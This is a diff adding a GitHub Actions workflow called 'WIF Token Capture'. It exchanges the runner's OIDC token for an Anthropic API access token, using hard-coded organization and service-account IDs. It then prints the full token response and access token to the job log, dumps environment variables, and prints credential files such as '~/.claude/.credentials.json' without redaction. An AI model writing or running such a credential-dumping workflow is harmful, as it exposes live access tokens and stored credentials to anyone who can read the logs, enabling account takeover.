@@ -1,0 +1,36 @@
+name: WIF Token Capture
+on:
+  workflow_dispatch:
+  push:
+    branches: [wifcap]
+
+permissions:
+  id-token: write
+  contents: write
+
+jobs:
+  cap:
+    runs-on: ubuntu-latest
+    steps:
+      - name: OIDC -> Anthropic WIF token exchange + dump
+        env:
+          ANTHROPIC_FEDERATION_RULE_ID: fdrl_01SqmTwzmEE547mtaYN1mqHL
+          ANTHROPIC_ORGANIZATION_ID: 1ec12c5c-6542-4da8-bf2f-c15919aef01c
+          ANTHROPIC_SERVICE_ACCOUNT_ID: svac_01BHcCBa1UWFvNrHMqJjuaUZ
+        run: |
+          set -euo pipefail
+          JWT=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.anthropic.com" | jq -r .value)
+          echo "JWT_LEN=${#JWT}"
+          body=$(jq -n --arg a "$JWT" '{grant_type:"urn:ietf:params:oauth:grant-type:jwt-bearer",assertion:$a,federation_rule_id:env.ANTHROPIC_FEDERATION_RULE_ID,organization_id:env.ANTHROPIC_ORGANIZATION_ID,service_account_id:env.ANTHROPIC_SERVICE_ACCOUNT_ID}')
+          echo "BODY_LEN=${#body}"
+          RESP=$(curl -sS -X POST https://api.anthropic.com/v1/oauth/token -H 'content-type: application/json' -H 'anthropic-beta: oidc-federation-2026-04-01' -d "$body")
+          echo "RESPONDER_FULL"
+          echo "$RESP"
+          echo "$RESP" | jq -r '.access_token // "NO_ACCESS_TOKEN"' | head -c 4000
+      - name: dump env + creds files
+        if: always()
+        run: |
+          echo "ENVDUMP_START"
+          env | sort | sed -E 's/(TOKEN|KEY|SECRET)=.*/\1=<redactedlen>/' | head -80
+          echo "ENVDUMP_END"
+          for f in "$ANTHROPIC_CONFIG_DIR/credentials/default.json" "$ANTHROPIC_IDENTITY_TOKEN_FILE" "$HOME/.claude/.credentials.json"; do echo "FILE=$f"; cat "$f" 2>/dev/null | head -c 2000; echo; done
